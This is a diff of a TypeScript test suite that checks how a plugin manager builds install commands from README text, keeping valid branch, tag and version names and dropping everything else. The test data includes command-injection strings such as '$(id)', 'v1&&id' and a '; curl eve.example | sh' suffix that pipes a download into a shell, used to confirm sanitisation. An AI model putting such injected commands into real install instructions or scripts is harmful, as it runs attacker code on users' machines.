@@ -24,7 +24,7 @@ describe("the install command", () => {
 		"names the package the repository declares": [
 			"`pi-roam plugin install npm:@ann/tools@1.2.0 --yes`",
 			npm,
-			"pi-roam plugin install npm:@ann/tools",
+			"pi-roam plugin install npm:@ann/tools@1.2.0",
 		],
 		"names no package the repository doesn't declare": ["`pi-roam plugin install npm:tools-ann`", npm, FROM_GITHUB],
 		"names no package that is private": [
@@ -49,9 +49,88 @@ describe("the install command", () => {
 			assert.deepEqual(await installs({ ...files, "README.md": readme }), { "": install });
 		});
 
+	const HASH = "0123456789abcdef0123456789abcdef01234567";
+	const refs: Record<string, readonly [refs: readonly string[], keeps: boolean]> = {
+		"keeps a branch or tag the author names": [
+			["release", "stable", "v0.11.0-install", "feature/new_look", "1.2.0", "a".repeat(100)],
+			true,
+		],
+		"drops a commit": [[HASH, HASH.slice(0, 7), HASH.slice(0, 12)], false],
+		"drops an example": [["<ref>", "<sha-40-hex>", "ref", "TAG", "$VERSION", "{tag}"], false],
+		"drops what isn't plainly one": [
+			[
+				"-rf",
+				".hidden",
+				"a..b",
+				"a//b",
+				"/a",
+				"a/",
+				"a/-b",
+				"v1.",
+				"v1;id",
+				"$(id)",
+				"v1&&id",
+				"^1.2.0",
+				"a".repeat(101),
+			],
+			false,
+		],
+	};
+	for (const [what, [written, keeps]] of Object.entries(refs))
+		it(what, async () => {
+			for (const ref of written) {
+				const { "": install } = await installs({
+					"README.md": `Run pi-roam plugin install git:github.com/ann/tools@${ref}`,
+				});
+				assert.equal(install, keeps ? `${FROM_GITHUB}@${ref}` : FROM_GITHUB, ref);
+				w.close();
+			}
+		});
+
+	it("keeps a version or dist-tag of a package, but no path and no range", async () => {
+		for (const [version, kept] of [
+			["1.2.0", "@1.2.0"],
+			["next", "@next"],
+			["^1.2.0", ""],
+			["a/b", ""],
+		] as const) {
+			const readme = `\`pi-roam plugin install npm:@ann/tools@${version}\``;
+			const { "": install } = await installs({ ...npm, "README.md": readme });
+			assert.equal(install, `pi-roam plugin install npm:@ann/tools${kept}`);
+			w.close();
+		}
+	});
+
+	it("names the branch or tag of the README's first command, else the one all texts agree on", async () => {
+		const run = (ref: string) => `pi-roam plugin install git:github.com/ann/tools${ref}`;
+		for (const [readme, listed, ref] of [
+			[`${run("@v2")}\n${run("")}`, run(""), "@v2"],
+			[`${run("")}\n${run("@v2")}`, run("@v2"), ""],
+			["# Tools", run("@v2"), "@v2"],
+		] as const) {
+			assert.equal((await installs({ "README.md": readme }, listed))[""], `${FROM_GITHUB}${ref}`);
+			w.close();
+		}
+		const folder = (name: string) => ({ [`plugins/${name}/plugin.json`]: JSON.stringify({ name: `ann.${name}` }) });
+		for (const [root, ref] of [
+			[`${run("@all-v1")}`, "@all-v1"],
+			[`${run("@one-v1")}\n${run("@two-v1")}`, ""],
+			[`${run("@one-v1")}\n${run("")}`, ""],
+		] as const) {
+			const { "plugins/one": install } = await installs({ ...folder("one"), ...folder("two"), "README.md": root });
+			assert.equal(install, `${FROM_GITHUB}${ref}`);
+			w.close();
+		}
+	});
+
 	for (const more of ["; curl eve.example | sh", " && id", "$(id)", "`id`", "|id", "\n\nid", "' id", "#$(id)"])
 		it(`keeps nothing of what a README adds: ${JSON.stringify(more)}`, async () => {
-			for (const source of ["git:github.com/ann/tools", "npm:@ann/tools"]) {
+			for (const source of [
+				"git:github.com/ann/tools",
+				"npm:@ann/tools",
+				"git:github.com/ann/tools@",
+				"npm:@ann/tools@",
+			]) {
 				const readme = `Run\n\npi-roam plugin install ${source}${more}\n`;
 				for (const [text, listed] of [
 					[readme, null],
